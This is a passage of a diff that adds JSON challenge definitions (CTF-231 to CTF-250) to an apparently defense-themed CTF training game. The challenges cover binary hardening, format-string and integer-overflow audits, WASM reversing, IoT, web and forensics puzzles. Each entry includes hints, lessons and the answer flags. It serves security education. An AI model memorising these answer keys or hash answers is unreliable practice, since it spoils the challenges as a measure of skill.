+      "hint": "Run: checksec legacy_auth.elf",
+      "toolHint": "checksec",
+      "lesson": "Always inspect binaries with checksec — missing NX, Stack Canary, PIE, and Full RELRO turn memory bugs into critical compromises."
+    },
+    {
+      "num": 232,
+      "id": "CTF-232",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Pwn",
+      "domain": "Pwn // Binary Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Pwn Defense #02: Live Compiler Hardening Flag Patch",
+      "prompt": "[⚡ LIVE ACTION] Harden \"legacy_auth.elf\" with Stack Canary, NX, PIE, and Full RELRO (-fstack-protector-strong -Wl,-z,relro,-z,now -fPIE -pie) LIVE via \"patch compiler hardened-elf\"!",
+      "answers": [
+        "fs{patch_compiler_hardened}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+compiler\\s+hardened-elf$"
+      ],
+      "actionExample": "patch compiler hardened-elf",
+      "hint": "Execute live command: patch compiler hardened-elf",
+      "toolHint": "patch",
+      "lesson": "Modern compiler hardening flags provide powerful defense-in-depth against memory corruption bugs."
+    },
+    {
+      "num": 233,
+      "id": "CTF-233",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Pwn",
+      "domain": "Pwn // Binary Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "Pwn Defense #03: Stack Frame Offset Math (gdb-lab)",
+      "prompt": "[BINARY DEFENSE] Inspect \"gdb-lab legacy_auth.elf\" — examine the stack frame distance from username[48] (rbp-0x40) to is_admin (rbp-0x10) to understand why unbounded gets() corrupts adjacent variables, then submit the AUDIT_FLAG!",
+      "answers": [
+        "fs{stack_offset_48}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: gdb-lab legacy_auth.elf",
+      "toolHint": "gdb-lab",
+      "lesson": "Understanding stack layout proves why replacing unbounded gets()/strcpy() with bounded fgets()/strlcpy() or Rust is essential."
+    },
+    {
+      "num": 234,
+      "id": "CTF-234",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Pwn",
+      "domain": "Pwn // Binary Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "Pwn Defense #04: Format-String Vulnerability Audit",
+      "prompt": "[BINARY DEFENSE] Inspect \"checksec fmt_logger.elf\" AND \"gdb-lab fmt_logger.elf\" — spot why passing user_input directly to printf(user_input) leaks stack pointers, and submit the safe-fix AUDIT_FLAG!",
+      "answers": [
+        "fs{fmt_str_safe_s}",
+        "fs{gdb_fmt_literal}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: checksec fmt_logger.elf  OR  gdb-lab fmt_logger.elf",
+      "toolHint": "checksec",
+      "lesson": "Always supply a compile-time literal format specifier printf(\"%s\", buf) and compile with -Wformat-security."
+    },
+    {
+      "num": 235,
+      "id": "CTF-235",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Pwn",
+      "domain": "Pwn // Binary Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "Pwn Defense #05: 16-Bit Integer Overflow Wrap Audit",
+      "prompt": "[BINARY DEFENSE] Inspect \"checksec alloc_calc.elf\" AND \"gdb-lab alloc_calc.elf\" — trace how uint16_t (16385 * 4) wraps modulo 65536 down to 4 bytes, and submit the AUDIT_FLAG!",
+      "answers": [
+        "fs{int16_wrap_4bytes}",
+        "fs{checked_mul_safe}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: checksec alloc_calc.elf  OR  gdb-lab alloc_calc.elf",
+      "toolHint": "gdb-lab",
+      "lesson": "Use checked integer arithmetic (__builtin_mul_overflow / Rust checked_mul) before every heap allocation calculation."
+    },
+    {
+      "num": 236,
+      "id": "CTF-236",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Reversing",
+      "domain": "Reversing // WebAssembly",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "Reversing #04: WASM Gate Dual-Cipher Reverse",
+      "prompt": "[REVERSING LAB] Inspect \"wasm_gate.wasm\" via \"decompile wasm_gate.wasm\" — invert the validation pipeline (Atbash -> Caesar -9) offline and wrap the recovered word in FS{...}!",
+      "answers": [
+        "fs{wasm_lock}",
+        "wasm_lock"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: decompile wasm_gate.wasm -> atbash <target> -> caesar -9 <out> -> flag FS{WASM_LOCK}",
+      "toolHint": "decompile",
+      "lesson": "Client-side WebAssembly logic is fully inspectable by analysts — never trust client-only gate checks for server secrets."
+    },
+    {
+      "num": 237,
+      "id": "CTF-237",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Pwn",
+      "domain": "Reversing // Live Memory Safety",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Reversing #05: Live Memory-Safe Language Migration Policy",
+      "prompt": "[⚡ LIVE ACTION] Adopt CISA/NSA memory-safety guidance by migrating the unsafe C parser service to Rust/WebAssembly sandboxing LIVE via \"patch parser rust-safe\"!",
+      "answers": [
+        "fs{patch_parser_rust}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+parser\\s+rust-safe$"
+      ],
+      "actionExample": "patch parser rust-safe",
+      "hint": "Execute live command: patch parser rust-safe",
+      "toolHint": "patch",
+      "lesson": "Memory-safety bugs drive ~70% of critical CVEs — adopting Rust or bounds-checked runtimes kills entire vulnerability classes."
+    },
+    {
+      "num": 238,
+      "id": "CTF-238",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Mobile & Hardware",
+      "domain": "Mobile & Hardware // Hardware Lock",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Hardware #03: Live Production UART & JTAG Fuse Lock",
+      "prompt": "[⚡ LIVE ACTION] Earlier \"firmware-inspect router_fw_v2.bin\" revealed an unauthenticated UART root shell! Blow debug fuses & disable UART root shell LIVE via \"patch hardware lock-uart-jtag\"!",
+      "answers": [
+        "fs{patch_hw_uart}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+hardware\\s+lock-uart-jtag$"
+      ],
+      "actionExample": "patch hardware lock-uart-jtag",
+      "hint": "Execute live command: patch hardware lock-uart-jtag",
+      "toolHint": "patch",
+      "lesson": "Locking JTAG/SWD debug interfaces and disabling UART shells prevents trivial physical firmware extraction."
+    },
+    {
+      "num": 239,
+      "id": "CTF-239",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Mobile & Hardware",
+      "domain": "Mobile & Hardware // BLE Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Hardware #04: Live BLE LE Secure Connections Bonding",
+      "prompt": "[⚡ LIVE ACTION] Require cryptographic pairing + replay-resistant nonces on BLE characteristic 0xFF11 LIVE via \"patch ble require-bonding\"!",
+      "answers": [
+        "fs{patch_ble_bond}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+ble\\s+require-bonding$"
+      ],
+      "actionExample": "patch ble require-bonding",
+      "hint": "Execute live command: patch ble require-bonding",
+      "toolHint": "patch",
+      "lesson": "Enforcing BLE LE Secure Connections bonding with nonces blocks unauthorized wireless replay commands."
+    },
+    {
+      "num": 240,
+      "id": "CTF-240",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Mobile & Hardware",
+      "domain": "Mobile & Hardware // iOS Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Mobile #03: Live iOS ATS Strict HTTPS Enforcement",
+      "prompt": "[⚡ LIVE ACTION] Earlier \"plist-inspect ios_wallet.plist\" found NSAllowsArbitraryLoads=true! Enforce strict App Transport Security HTTPS LIVE via \"patch ios ats-strict\"!",
+      "answers": [
+        "fs{patch_ios_ats}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+ios\\s+ats-strict$"
+      ],
+      "actionExample": "patch ios ats-strict",
+      "hint": "Execute live command: patch ios ats-strict",
+      "toolHint": "patch",
+      "lesson": "Keeping iOS ATS enabled prevents cleartext HTTP leaks and enforces TLS 1.2+/1.3 certificate validation."
+    },
+    {
+      "num": 241,
+      "id": "CTF-241",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Stego",
+      "domain": "Stego // Metadata OPSEC",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Stego #07: Live Image Upload EXIF Strip Pipeline",
+      "prompt": "[⚡ LIVE ACTION] Earlier \"exiftool banner_exif.jpg\" showed hidden EXIF comments! Enable automatic server-side EXIF/GPS stripping on all uploaded images LIVE via \"patch media strip-exif\"!",
+      "answers": [
+        "fs{patch_media_exif}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+media\\s+strip-exif$"
+      ],
+      "actionExample": "patch media strip-exif",
+      "hint": "Execute live command: patch media strip-exif",
+      "toolHint": "patch",
+      "lesson": "Re-encoding uploads and stripping EXIF metadata protects user privacy (GPS coordinates) and removes embedded stego/polyglot blobs."
+    },
+    {
+      "num": 242,
+      "id": "CTF-242",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "OSINT",
+      "domain": "OSINT // Full Chain Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "ELITE OSINT Boss: Multi-Source Infrastructure Correlation",
+      "prompt": "[ELITE OSINT] Correlate 3 passive lab artifacts: \"tls-cert lab-vault-01.fs.local\", \"whois-lab 185.220.101.45\", and \"git-log\" — compute the SHA-256 of \"9941:AS205100:7c88d10\" using \"hash 9941:AS205100:7c88d10\" and submit the first 10 hex chars!",
+      "answers": [
+        "54d9c841d1",
+        "54d9c841d1749b8b4f307a0cec22ac1822d9309318f3375d5e23e16eba8e24d4"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Verify CT SAN (9941), ASN (AS205100), commit (7c88d10), then run: hash 9941:AS205100:7c88d10 -> first 10 hex chars!",
+      "toolHint": "hash",
+      "lesson": "Synthesizing CT logs, ASN/WHOIS, and Git history creates verifiable passive threat-intelligence dossiers."
+    },
+    {
+      "num": 243,
+      "id": "CTF-243",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Reversing",
+      "domain": "Reversing // Multi-Stage Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "ELITE Reversing Boss: Dual-Artifact Key Synthesis",
+      "prompt": "[ELITE REVERSING] Combine the serial integer from \"decompile license_check.elf\" (105) with the XOR key byte from \"objdump xor_vault.bin\" (4D): run \"hmac 105-4D rev-master\" and submit the first 10 hex chars!",
+      "answers": [
+        "92fc46f91c",
+        "92fc46f91ccacd254d67f162e5b967e36d1c32e3617f4a6aca8d576831929a95"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Solve license_check.elf (105) & xor_vault.bin (4D), then run: hmac 105-4D rev-master -> first 10 hex chars!",
+      "toolHint": "hmac",
+      "lesson": "Linking constants extracted across multiple binaries mirrors real multi-module malware family reverse engineering."
+    },
+    {
+      "num": 244,
+      "id": "CTF-244",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Pwn",
+      "domain": "Pwn // Binary Defense Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "ELITE Pwn Defense Boss: Full Stack + Heap Safety Verification",
+      "prompt": "[ELITE BINARY DEFENSE] Combine the exact stack offset from \"gdb-lab legacy_auth.elf\" (48) and the wrapped allocation bytes from \"gdb-lab alloc_calc.elf\" (4): run \"hash offset48-wrap4\" and submit the first 10 hex chars!",
+      "answers": [
+        "3b26ca246d",
+        "3b26ca246d80515e5aac5000a1892a7a374839eade3f422c98639ca2bb9b457a"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Inspect gdb-lab legacy_auth.elf (48) & gdb-lab alloc_calc.elf (4), then run: hash offset48-wrap4 -> first 10 hex chars!",
+      "toolHint": "gdb-lab",
+      "lesson": "Mastering both stack layout bounds and integer wrap-around arithmetic equips engineers to audit C/C++ code safely."
+    },
+    {
+      "num": 245,
+      "id": "CTF-245",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Stego",
+      "domain": "Stego // Multi-Media Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "ELITE Stego Boss: 3-Medium Forensic Synthesis",
+      "prompt": "[ELITE STEGO] Unwrap this combined 3-layer stego evidence blob (Base32 -> Base64 -> ROT13): \"KUYFUN2SNNSFGVSFJJTFEMCWK5MDC4CPKJVWIU2SLAYD2===\" offline in TerminalDeck!",
+      "answers": [
+        "fs{stego_tri_master}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: b32dec <blob> -> b64dec <out> -> rot13 <out>  (or open \"codec\" + AUTO-DECODE!)",
+      "toolHint": "autodecode",
+      "lesson": "Chaining decoders offline cleanly uncovers nested payloads carved from EXIF, PNG trailers, and audio streams."
+    },
+    {
+      "num": 246,
+      "id": "CTF-246",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Mobile & Hardware",
+      "domain": "Mobile & Hardware // Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "ELITE Mobile & Hardware Boss: Full IoT/Mobile Audit Synthesis",
+      "prompt": "[ELITE MOBILE/HW] Combine the router UART baud rate from \"firmware-inspect router_fw_v2.bin\" (115200) and the BLE GATT door service UUID from \"firmware-inspect smartlock_ble.gatt\" (0xFF10): run \"hmac 115200 0xFF10\" and submit the first 10 hex chars!",
+      "answers": [
+        "da10321cee",
+        "da10321ceeabb1b032f78b6f3130357c2f5f3adf1d15ba3d2771830d23fb0a3a"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Check firmware-inspect router_fw_v2.bin (115200) & smartlock_ble.gatt (0xFF10), then run: hmac 115200 0xFF10 -> first 10 hex chars!",
+      "toolHint": "firmware-inspect",
+      "lesson": "Full-stack IoT audits inspect mobile apps, wireless BLE/Wi-Fi protocols, AND underlying embedded firmware together."
+    },
+    {
+      "num": 247,
+      "id": "CTF-247",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Web",
+      "domain": "Web // Full-Chain Recon Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "ELITE Web Boss: Cross-VM Multi-Endpoint Correlation",
+      "prompt": "[ELITE WEB] Correlate 3 live sandbox targets: \"curl http://10.10.20.22/swagger.json\" (2022), \"curl http://10.10.35.60/account/settings/avatar.css\" (3560), and \"curl http://10.10.50.90/static/app.bundle.js\" (9042). Run \"hash 2022-3560-9042\" and submit the first 10 hex chars!",
+      "answers": [
+        "2e2b10a49c",
+        "2e2b10a49cc4041c94ef22f7c8aad1a0e156dcfa5539936100da0d5864d0a5e7"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Probe all 3 targets via curl, then run: hash 2022-3560-9042 -> first 10 hex chars!",
+      "toolHint": "curl",
+      "lesson": "Real enterprise web assessments correlate exposed specs, CDN caching flaws, and frontend secret leaks across microservices."
+    },
+    {
+      "num": 248,
+      "id": "CTF-248",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Forensics",
+      "domain": "Forensics // Full IR Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "ELITE DFIR Boss: Multi-Log Timeline Reconstruction",
+      "prompt": "[ELITE FORENSICS] Correlate 3 live workstation artifacts: auth.log brute-force IP (185.220.101.45), rogue beacon PID from \"ps aux\" (4821), and audit.log execve syscall (59). Run \"hmac 185.220.101.45 4821:59\" and submit the first 10 hex chars!",
+      "answers": [
+        "a6a8fb4067",
+        "a6a8fb4067c9e2d376c5f7e7ddea86790a32860972074c7f3adc1202e9f9345f"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Correlate auth.log + ps aux + audit.log, then run: hmac 185.220.101.45 4821:59 -> first 10 hex chars!",
+      "toolHint": "grep",
+      "lesson": "Correlating network logs, live process trees, and kernel auditd syscalls builds airtight forensic incident timelines."
+    },
+    {
+      "num": 249,
+      "id": "CTF-249",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Crypto",
+      "domain": "Crypto // 5-Layer Apex Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "ELITE Crypto Boss: 5-Stage Offline Cipher Gauntlet",
+      "prompt": "[ELITE CRYPTO] Break all 4 stacked layers offline (URL -> Base64 -> Repeating-XOR \"GUARD\" -> Rev): \"%4D%32%45%67%4D%47%51%67%4D%44%51%67%4D%44%49%67%4D%44%55%67%4D%54%67%67%4D%44%63%67%4D%44%51%67%4D%47%49%67%4D%44%55%67%4D%47%49%67%4D%47%45%67%4D%44%51%67%4D%44%51%67%4D%47%51%67%4D%44%45%67%4D%6D%55%67%4D%54%49%67%4D%54%51%3D\"! Chain: urldec -> b64dec -> xor GUARD -> rev!",
+      "answers": [
+        "fs{five_layer_apex}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: urldec <blob> -> b64dec <out> -> xor GUARD <out> -> rev <out>",
+      "toolHint": "autodecode",
+      "lesson": "Deobfuscating 4+ stacked encoding & cipher layers offline proves elite cryptanalysis precision."
+    },
+    {
+      "num": 250,
+      "id": "CTF-250",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Crypto",
+      "domain": "Grandmaster Finale // All 9 Categories",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "GRANDMASTER CAPSTONE (250/250): Unbreakable White-Hat Seal",
+      "prompt": "[🏆 FINAL BOSS 250/250] Synthesize your mastery across ALL 9 CTF Categories (Web, Crypto, Forensics, OSINT, Reversing, Pwn Defense, Stego, Misc, Mobile & Hardware)! Unwrap this final 4-layer Sovereign Seal: \"M2MgNjAgNzAgNmEgMWUgMTkgMTMgMWYgMDkgMGEgMGIgMGYgMGMgMGEgMGMgMGMgMWUgMWMgMGQgMGEgMTkgMmIgMGQgMGQ=\" (b64dec -> xor APEX -> rev -> atbash) to unlock FULL UNRESTRICTED WORLD CYBER-INTEL & TIER-1 WALL OF FAME!",
+      "answers": [
+        "fs{ciso_grandmaster_250}",
+        "ciso_grandmaster_250"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: b64dec <seal> -> xor APEX <out> -> rev <out> -> atbash <out> -> flag FS{CISO_GRANDMASTER_250}",
+      "toolHint": "b64dec",
+      "lesson": "CONGRATULATIONS, CISO GRANDMASTER WHITE-HAT! You conquered ALL 250/250 Un-Googleable Hands-On CTF Missions across all 9 cybersecurity disciplines (67,500 XP) — FULL UNRESTRICTED WORLD ACCESS & OFFICIAL WALL OF FAME ARE UNLOCKED!"
     }
   ]
 };
